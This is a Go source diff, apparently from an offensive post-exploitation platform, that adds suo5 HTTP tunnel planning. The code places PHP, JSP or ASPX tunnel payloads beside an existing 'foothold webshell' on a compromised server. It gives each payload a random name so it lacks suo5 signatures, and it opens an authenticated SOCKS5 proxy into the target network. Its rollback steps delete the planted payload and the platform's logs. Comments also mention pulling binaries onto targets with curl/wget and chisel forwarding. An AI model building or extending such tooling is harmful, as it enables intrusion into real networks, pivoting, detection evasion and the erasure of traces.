@@ -106,11 +106,12 @@ type Plan struct {
 	// DownloadURL 非空时目标侧用 curl/wget 下载二进制；空则平台经会话上传。
 	DownloadURL string `json:"download_url,omitempty"`
 	// suo5 适配器字段。
-	ShellURL    string `json:"shell_url,omitempty"` // 立足点 webshell URL
-	PayloadFile string `json:"payload_file,omitempty"`
-	PayloadName string `json:"payload_name,omitempty"`
-	PayloadPath string `json:"payload_path,omitempty"`
-	PayloadURL  string `json:"payload_url,omitempty"`
+	ShellURL    string `json:"shell_url,omitempty"`    // 立足点 webshell URL
+	SessionKind string `json:"session_kind,omitempty"` // 会话类型（决定 payload 语言）
+	PayloadFile string `json:"payload_file,omitempty"` // 平台侧 payload 本地路径
+	PayloadName string `json:"payload_name,omitempty"` // 目标侧随机文件名
+	PayloadPath string `json:"payload_path,omitempty"` // 目标侧绝对路径（部署时由 pwd 得出）
+	PayloadURL  string `json:"payload_url,omitempty"`  // payload 的 Web URL（--auth 上游）
 }
 
 // PlanOpts 是 chisel 计划生成输入。端口分配所需的占用集合与绑定检查由调用方
@@ -266,8 +267,59 @@ func PlanPortfwd(o *PlanOpts) (*Plan, error) {
 	return p, nil
 }
 
+// Suo5Lang 把会话类型归一化为 suo5 payload 语言：php / jsp / aspx。纯函数。
+// http_phpcmd（命令马）与 http_phpenc（传输加密马）目标侧仍执行 PHP。
+func Suo5Lang(kind string) string {
+	s := strings.ToLower(strings.TrimSpace(kind))
+	s = strings.TrimPrefix(s, "http_")
+	s = strings.TrimSuffix(s, "enc")
+	s = strings.TrimSuffix(s, "cmd")
+	switch s {
+	case "php", "jsp", "aspx":
+		return s
+	}
+	return ""
+}
+
+// Suo5PayloadFile 按会话类型返回默认 payload 文件名（suo5.php/jsp/aspx）。纯函数。
+func Suo5PayloadFile(kind string) (string, error) {
+	lang := Suo5Lang(kind)
+	if lang == "" {
+		return "", fmt.Errorf("会话类型 %q 无对应 suo5 payload（支持 php/phpcmd/phpenc/jsp/jspenc/aspx）", kind)
+	}
+	return "suo5." + lang, nil
+}
+
+// Suo5Args 组装 suo5 CLI 参数（-t 上游 payload URL，-l 平台回环 socks，
+// --auth 必启用）。口令只随命令行与 deploy_params 持久化；入口绑 127.0.0.1。纯函数。
+func Suo5Args(payloadURL string, port int, user, pass string) []string {
+	return []string{
+		"-t", payloadURL,
+		"-l", "127.0.0.1:" + strconv.Itoa(port),
+		"--auth", user + ":" + pass,
+	}
+}
+
+// Suo5PayloadURL 由 webshell URL 换文件名得 payload URL（同目录），清空查询串。纯函数。
+func Suo5PayloadURL(shellURL, name string) (string, error) {
+	u, err := url.Parse(shellURL)
+	if err != nil || u.Scheme == "" || u.Host == "" {
+		return "", fmt.Errorf("非法 shell_url %q", shellURL)
+	}
+	dir := path.Dir(u.Path)
+	if dir == "." || dir == "" {
+		dir = "/"
+	}
+	u.Path = path.Join(dir, name)
+	u.RawQuery = ""
+	u.Fragment = ""
+	return u.String(), nil
+}
+
 // PlanSuo5 生成 suo5 HTTP 隧道计划：payload 与 webshell 同目录，平台侧
 // 起 suo5 客户端，平台回环 127.0.0.1:SocksPort 为带鉴权的 socks5 入口。
+// SessionKind 决定默认 payload 语言；PayloadFile 为空时部署阶段再从
+// payloads 目录按语言选择。
 func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 	if strings.TrimSpace(o.ShellURL) == "" {
 		return nil, fmt.Errorf("suo5 需要 shell_url（立足点 webshell 地址）")
@@ -276,12 +328,19 @@ func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 	if err != nil || u.Scheme == "" || u.Host == "" {
 		return nil, fmt.Errorf("非法 shell_url %q", o.ShellURL)
 	}
+	sessionKind := strings.TrimSpace(o.SessionKind)
+	payloadFile := strings.TrimSpace(o.PayloadFile)
 	payloadName := strings.TrimSpace(o.PayloadName)
-	if payloadName == "" && o.PayloadFile != "" {
-		payloadName = filepath.Base(o.PayloadFile)
+	ext := filepath.Ext(payloadName)
+	if ext == "" && payloadFile != "" {
+		ext = filepath.Ext(payloadFile)
 	}
-	if payloadName == "" {
-		return nil, fmt.Errorf("suo5 需要 payload_name 或 payload_file")
+	if ext == "" {
+		def, derr := Suo5PayloadFile(sessionKind)
+		if derr != nil {
+			return nil, fmt.Errorf("suo5 需要 payload_name/payload_file，或可识别的 session_kind: %w", derr)
+		}
+		ext = filepath.Ext(def)
 	}
 	user, pass, err := newAuth()
 	if err != nil {
@@ -300,14 +359,22 @@ func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 	}
 	o.UsedPorts[socksPort] = true
 
-	payloadPath := path.Join(path.Dir(u.Path), payloadName)
-	if !strings.HasPrefix(payloadPath, "/") {
-		payloadPath = "/" + payloadPath
+	if payloadName == "" {
+		payloadName = payloadFile
+		if payloadName != "" {
+			payloadName = filepath.Base(payloadName)
+		}
 	}
-	payloadURL := *u
-	payloadURL.Path = payloadPath
-	payloadURL.RawQuery = ""
-	payloadURL.Fragment = ""
+	if payloadName == "" {
+		// 随机名，不落 suo5 特征前缀。
+		payloadName = tag + ext
+	} else if filepath.Ext(payloadName) == "" {
+		payloadName += ext
+	}
+	payloadURL, err := Suo5PayloadURL(o.ShellURL, payloadName)
+	if err != nil {
+		return nil, err
+	}
 
 	verify := strings.TrimSpace(o.VerifyAddr)
 	if verify == "" {
@@ -322,7 +389,7 @@ func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 		verify = net.JoinHostPort(u.Hostname(), port)
 	}
 	entry := net.JoinHostPort("127.0.0.1", strconv.Itoa(socksPort))
-	return &Plan{
+	p := &Plan{
 		Kind:         KindSocks,
 		Adapter:      AdapterSuo5,
 		TaskID:       o.TaskID,
@@ -336,43 +403,52 @@ func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 		ServerLog:    o.DataDir + "/suo5-" + tag + ".log",
 		VerifyAddr:   verify,
 		ShellURL:     o.ShellURL,
-		PayloadFile:  o.PayloadFile,
+		SessionKind:  sessionKind,
+		PayloadFile:  payloadFile,
 		PayloadName:  payloadName,
-		PayloadPath:  payloadPath,
-		PayloadURL:   payloadURL.String(),
-	}, nil
+		PayloadURL:   payloadURL,
+	}
+	p.ServerArgs = Suo5Args(p.PayloadURL, socksPort, user, pass)
+	return p, nil
 }
 
-// SelectSuo5Payload 从 payloads 目录挑与会话类型匹配的载荷文件（文件名含
-// kind，如 php/jsp/aspx 优先），否则回退首个普通文件。
+// SelectSuo5Payload 从 payloads 目录按会话语言挑载荷（suo5.php/jsp/aspx）。
+// 语言明确时不回退到其他语言（避免把 aspx 投给 PHP 目标）；语言未知时回退
+// 目录中首个普通文件，供显式指定 payload 的调用方使用。
 func SelectSuo5Payload(dir, kind string) (file, name string, err error) {
 	if strings.TrimSpace(dir) == "" {
-		return "", "", fmt.Errorf("未配置 suo5 payloads 目录（settings tunnel_suo5_payloads_dir）")
+		return "", "", fmt.Errorf("未配置 suo5 payloads 目录：设置 settings tunnel_suo5_payloads_dir（或 KAIYANG_SUO5_PAYLOADS_DIR / 放入 data/tools/suo5-payloads）后重试")
 	}
 	entries, err := os.ReadDir(dir)
 	if err != nil {
 		return "", "", fmt.Errorf("读取 suo5 payloads 目录 %s 失败: %w", dir, err)
 	}
-	kind = strings.ToLower(strings.TrimSpace(kind))
+	lang := Suo5Lang(kind)
 	fallback := ""
 	fallbackPath := ""
+	names := make([]string, 0, len(entries))
 	for _, e := range entries {
 		if e.IsDir() {
 			continue
 		}
 		n := e.Name()
 		full := filepath.Join(dir, n)
-		if kind != "" && strings.Contains(strings.ToLower(n), kind) {
-			return full, n, nil
-		}
+		names = append(names, n)
 		if fallback == "" {
 			fallback, fallbackPath = n, full
 		}
+		if lang != "" && strings.EqualFold(filepath.Ext(n), "."+lang) {
+			return full, n, nil
+		}
+	}
+	if lang != "" {
+		return "", "", fmt.Errorf("suo5 payloads 目录 %s 中没有 .%s 载荷（会话类型 %q；可用文件: %s）",
+			dir, lang, kind, strings.Join(names, ", "))
 	}
 	if fallback != "" {
 		return fallbackPath, fallback, nil
 	}
-	return "", "", fmt.Errorf("suo5 payloads 目录 %s 中没有可用载荷文件", dir)
+	return "", "", fmt.Errorf("suo5 payloads 目录 %s 中没有可用载荷文件（需要 suo5.php/jsp/aspx）", dir)
 }
 
 // AuthfileContent 是 chisel --authfile 内容：JSON users 映射
@@ -393,6 +469,13 @@ type RollbackStep struct {
 
 // RollbackSteps 返回完整回滚序列（纯函数）。实际执行按失败深度截断。
 func (p *Plan) RollbackSteps() []RollbackStep {
+	if p.Adapter == AdapterSuo5 {
+		return []RollbackStep{
+			{Layer: "remote_payload", Action: "rm", Detail: "经会话删除目标侧 payload " + p.PayloadPath},
+			{Layer: "cli_process", Action: "kill", Detail: fmt.Sprintf("杀平台侧 suo5 CLI pid %d", p.ServerPID)},
+			{Layer: "server_log", Action: "rm", Detail: "删除平台侧日志 " + p.ServerLog},
+		}
+	}
 	return []RollbackStep{
 		{Layer: "remote_process", Action: "kill", Detail: fmt.Sprintf("经会话 kill 目标侧 pid %d（kill -0 + /proc/<pid>/cmdline 核对 %s）", p.RemotePID, p.RemoteBin)},
 		{Layer: "remote_files", Action: "rm", Detail: "经会话 rm -rf " + p.RemoteDir},
